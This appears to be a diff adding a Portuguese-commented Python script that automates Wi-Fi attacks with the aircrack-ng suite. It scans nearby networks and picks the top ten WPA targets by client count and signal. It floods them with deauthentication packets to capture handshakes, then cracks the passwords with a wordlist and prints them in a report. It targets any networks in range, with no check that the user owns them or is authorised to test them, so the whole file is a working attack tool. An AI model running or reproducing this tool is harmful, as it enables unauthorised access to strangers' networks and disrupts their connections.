@@ -1,0 +1,348 @@
+#!/usr/bin/env python3
+import subprocess
+import sys
+import os
+import time
+import csv
+import shutil
+import re
+import signal
+from typing import List, Dict, Optional
+# Cores para output
+GREEN = '\033[92m'
+RED = '\033[91m'
+YELLOW = '\033[93m'
+BLUE = '\033[94m'
+RESET = '\033[0m'
+def print_success(msg): print(f"{GREEN}[+] {msg}{RESET}")
+def print_error(msg): print(f"{RED}[!] {msg}{RESET}")
+def print_warning(msg): print(f"{YELLOW}[*] {msg}{RESET}")
+def print_info(msg): print(f"{BLUE}[i] {msg}{RESET}")
+def check_root():
+    if os.geteuid() != 0:
+        print_error("Este script precisa ser executado como root (sudo).")
+        sys.exit(1)
+def check_dependencies():
+    tools = ["airmon-ng", "airodump-ng", "aireplay-ng", "aircrack-ng"]
+    missing = []
+    for tool in tools:
+        if shutil.which(tool) is None:
+            missing.append(tool)
+    
+    if missing:
+        print_error(f"Ferramentas faltando: {', '.join(missing)}")
+        print_warning("Por favor, instale a suíte aircrack-ng:")
+        print_warning("  sudo apt update && sudo apt install aircrack-ng")
+        sys.exit(1)
+def get_wireless_interfaces() -> List[str]:
+    interfaces = []
+    try:
+        for iface in os.listdir('/sys/class/net'):
+            if os.path.isdir(f'/sys/class/net/{iface}/wireless'):
+                interfaces.append(iface)
+    except Exception:
+        pass
+    
+    if not interfaces:
+        try:
+            res = subprocess.run(['iwconfig'], capture_output=True, text=True)
+            for line in res.stdout.splitlines():
+                if 'no wireless extensions' not in line and len(line.split()) > 0:
+                    interfaces.append(line.split()[0])
+        except FileNotFoundError:
+            pass
+    return interfaces
+def start_monitor_mode(interface: str) -> str:
+    print_warning(f"Colocando {interface} em modo monitor...")
+    subprocess.run(['airmon-ng', 'check', 'kill'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    res = subprocess.run(['airmon-ng', 'start', interface], capture_output=True, text=True)
+    
+    output = res.stdout
+    match = re.search(r'monitor mode enabled on ([a-zA-Z0-9]+)', output)
+    if match:
+        mon_iface = match.group(1)
+        print_success(f"Modo monitor ativado em {mon_iface}")
+        return mon_iface
+    
+    res_iw = subprocess.run(['iwconfig', interface], capture_output=True, text=True)
+    if "Mode:Monitor" in res_iw.stdout:
+        return interface
+        
+    all_ifaces = os.listdir('/sys/class/net')
+    for iface in all_ifaces:
+        if interface in iface and 'mon' in iface:
+            return iface
+    print_error("Não foi possível determinar a interface de monitoramento.")
+    sys.exit(1)
+def scan_networks(interface: str, duration: int = 30) -> List[Dict]:
+    csv_prefix = "/tmp/wifi_scan_auto"
+    csv_file = f"{csv_prefix}-01.csv"
+    
+    # Limpar arquivos antigos
+    for f in os.listdir('/tmp'):
+        if f.startswith('wifi_scan_auto'):
+            os.remove(os.path.join('/tmp', f))
+    print_warning(f"Escaneando redes e clientes por {duration} segundos...")
+    
+    cmd = ['airodump-ng', '--output-format', 'csv', '-w', csv_prefix, interface]
+    proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    
+    try:
+        time.sleep(duration)
+    except KeyboardInterrupt:
+        pass
+    finally:
+        proc.terminate()
+        try:
+            proc.wait(timeout=1)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+            
+    if not os.path.exists(csv_file):
+        print_error("Falha ao criar arquivo de scan.")
+        return []
+    networks = {}
+    clients = []
+    
+    try:
+        with open(csv_file, 'r', encoding='utf-8', errors='ignore') as f:
+            lines = f.readlines()
+            in_clients_section = False
+            
+            for line in lines:
+                line = line.strip()
+                if not line: continue
+                
+                if line.startswith('Station MAC'):
+                    in_clients_section = True
+                    continue
+                
+                parts = [p.strip() for p in line.split(',')]
+                
+                if not in_clients_section:
+                    # Parse Networks
+                    if len(parts) < 14: continue
+                    if line.startswith('BSSID'): continue
+                    
+                    bssid = parts[0]
+                    channel = parts[3]
+                    privacy = parts[5]
+                    power = parts[8]
+                    essid = parts[13]
+                    
+                    if not essid: essid = "<Oculto>"
+                    
+                    try:
+                        pwr_int = int(power)
+                        if pwr_int == -1: pwr_int = -100
+                    except:
+                        pwr_int = -100
+                    networks[bssid] = {
+                        'bssid': bssid,
+                        'channel': channel,
+                        'privacy': privacy,
+                        'power': pwr_int,
+                        'essid': essid,
+                        'clients': []
+                    }
+                else:
+                    # Parse Clients
+                    if len(parts) < 6: continue
+                    station_mac = parts[0]
+                    client_power = parts[3]
+                    bssid_connected = parts[5]
+                    
+                    if bssid_connected in networks:
+                        networks[bssid_connected]['clients'].append(station_mac)
+                        
+    except Exception as e:
+        print_error(f"Erro ao ler CSV: {e}")
+        
+    return list(networks.values())
+def has_handshake(cap_file: str) -> bool:
+    if not os.path.exists(cap_file):
+        return False
+    res = subprocess.run(['aircrack-ng', cap_file], capture_output=True, text=True)
+    return "1 handshake" in res.stdout
+def capture_handshake(interface: str, target: Dict, output_prefix: str, timeout: int = 90) -> bool:
+    bssid = target['bssid']
+    channel = target['channel']
+    essid = target['essid']
+    clients = target['clients']
+    
+    client_str = f" ({len(clients)} clientes)" if clients else " (Sem clientes)"
+    print_info(f"Alvo: {essid} ({bssid}) Ch: {channel}{client_str}")
+    
+    dump_cmd = [
+        'airodump-ng',
+        '--bssid', bssid,
+        '--channel', channel,
+        '--write', output_prefix,
+        interface
+    ]
+    
+    dump_proc = subprocess.Popen(dump_cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    
+    start_time = time.time()
+    handshake_found = False
+    
+    try:
+        while (time.time() - start_time) < timeout:
+            # Estratégia de Deauth Agressiva
+            if clients:
+                for client in clients:
+                    # Aumentado para 15 pacotes
+                    subprocess.run(['aireplay-ng', '--deauth', '15', '-a', bssid, '-c', client, interface], 
+                                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            else:
+                # Broadcast
+                subprocess.run(['aireplay-ng', '--deauth', '15', '-a', bssid, interface], 
+                             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            
+            time.sleep(5)
+            
+            if has_handshake(f"{output_prefix}-01.cap"):
+                handshake_found = True
+                break
+                
+    except KeyboardInterrupt:
+        print_warning("Pulado pelo usuário.")
+    finally:
+        dump_proc.terminate()
+        try:
+            dump_proc.wait(timeout=1)
+        except:
+            dump_proc.kill()
+            
+    return handshake_found
+def crack_password(cap_file: str, bssid: str, wordlist: str) -> bool:
+    print_info(f"Tentando quebrar senha...")
+    out_file = f"/tmp/crack_{bssid.replace(':','')}.txt"
+    
+    cmd = ['aircrack-ng', '-w', wordlist, '-b', bssid, '-l', out_file, cap_file]
+    subprocess.run(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    
+    if os.path.exists(out_file):
+        with open(out_file, 'r') as f:
+            password = f.read().strip()
+        print_success(f"SENHA ENCONTRADA: {password}")
+        return password
+    else:
+        print_error("Senha não encontrada na wordlist.")
+        return None
+def main():
+    print_success("=== Auto Wifi Pentest v3 (Aggressive & Filtered) ===")
+    check_root()
+    check_dependencies()
+    
+    # 1. Interface
+    interfaces = get_wireless_interfaces()
+    if not interfaces:
+        print_error("Nenhuma interface wireless encontrada.")
+        sys.exit(1)
+        
+    print("\nInterfaces disponíveis:")
+    for i, iface in enumerate(interfaces):
+        print(f"{i+1}. {iface}")
+        
+    try:
+        idx = int(input("\nSelecione a interface (número): ")) - 1
+        if idx < 0 or idx >= len(interfaces): raise ValueError
+        selected_iface = interfaces[idx]
+    except:
+        print_error("Seleção inválida.")
+        sys.exit(1)
+        
+    # 2. Wordlist
+    default_wordlist = "/home/marcelo/projetos/wifi/wordlist-br/MrP4p3r"
+    print(f"\nWordlist padrão sugerida: {default_wordlist}")
+    wordlist = input("Caminho para a wordlist (Enter para usar padrão): ").strip()
+    if not wordlist:
+        wordlist = default_wordlist
+        
+    if not os.path.exists(wordlist):
+        print_error(f"Wordlist não encontrada: {wordlist}")
+        sys.exit(1)
+    # 3. Monitor Mode
+    mon_iface = start_monitor_mode(selected_iface)
+    
+    # 4. Scan
+    networks = scan_networks(mon_iface)
+    
+    # Filtragem e Ordenação
+    targets = []
+    for n in networks:
+        # Filtro 1: Apenas WPA/WPA2
+        if 'WPA' not in n['privacy'] and 'WEP' in n['privacy']:
+            continue
+            
+        # Filtro 2: Ignorar Ocultas
+        if not n['essid'] or n['essid'] == '<Oculto>':
+            continue
+            
+        # Filtro 3: Ignorar CabralMobile
+        if n['essid'] == 'CabralMobile':
+            continue
+            
+        targets.append(n)
+    
+    # Ordenação: Clientes > Sinal
+    targets.sort(key=lambda x: (len(x['clients']) > 0, x['power']), reverse=True)
+    
+    # Top 10
+    top_targets = targets[:10]
+    
+    if not top_targets:
+        print_error("Nenhuma rede WPA válida encontrada.")
+        sys.exit(1)
+        
+    print_success(f"\nTop {len(top_targets)} Alvos Selecionados:")
+    for i, net in enumerate(top_targets):
+        client_count = len(net['clients'])
+        client_tag = f"{GREEN}[{client_count} CLIENTES]{RESET}" if client_count > 0 else f"{YELLOW}[SEM CLIENTES]{RESET}"
+        print(f"{i+1}. {net['essid']} ({net['bssid']}) {client_tag} Power: {net['power']}")
+        
+    print("\nIniciando ataques automáticos...\n")
+    
+    results = []
+    
+    for net in top_targets:
+        print("----------------------------------------")
+        project_name = f"auto_{net['essid'].replace(' ', '_')}_{net['bssid'].replace(':','')}"
+        
+        for f in os.listdir('.'):
+            if f.startswith(project_name):
+                os.remove(f)
+                
+        captured = capture_handshake(mon_iface, net, project_name)
+        
+        if captured:
+            print_success("Handshake capturado!")
+            password = crack_password(f"{project_name}-01.cap", net['bssid'], wordlist)
+            if password:
+                results.append({'essid': net['essid'], 'status': 'CRACKED', 'password': password})
+            else:
+                results.append({'essid': net['essid'], 'status': 'Handshake OK, Password Fail', 'password': ''})
+        else:
+            print_warning("Handshake não capturado (timeout).")
+            results.append({'essid': net['essid'], 'status': 'No Handshake', 'password': ''})
+            
+    print("\n========================================")
+    print("RELATÓRIO FINAL")
+    print("========================================")
+    for res in results:
+        if res['status'] == 'CRACKED':
+            print(f"{GREEN}[SUCESSO] {res['essid']}: {res['password']}{RESET}")
+        elif 'Handshake OK' in res['status']:
+            print(f"{YELLOW}[FALHA]   {res['essid']}: Handshake pego, senha não encontrada{RESET}")
+        else:
+            print(f"{RED}[ERRO]    {res['essid']}: Handshake não capturado{RESET}")
+            
+    print("\nRestaurando rede...")
+    subprocess.run(['airmon-ng', 'stop', mon_iface], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    subprocess.run(['service', 'NetworkManager', 'restart'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+if __name__ == "__main__":
+    try:
+        main()
+    except KeyboardInterrupt:
+        print("\nSaindo...")
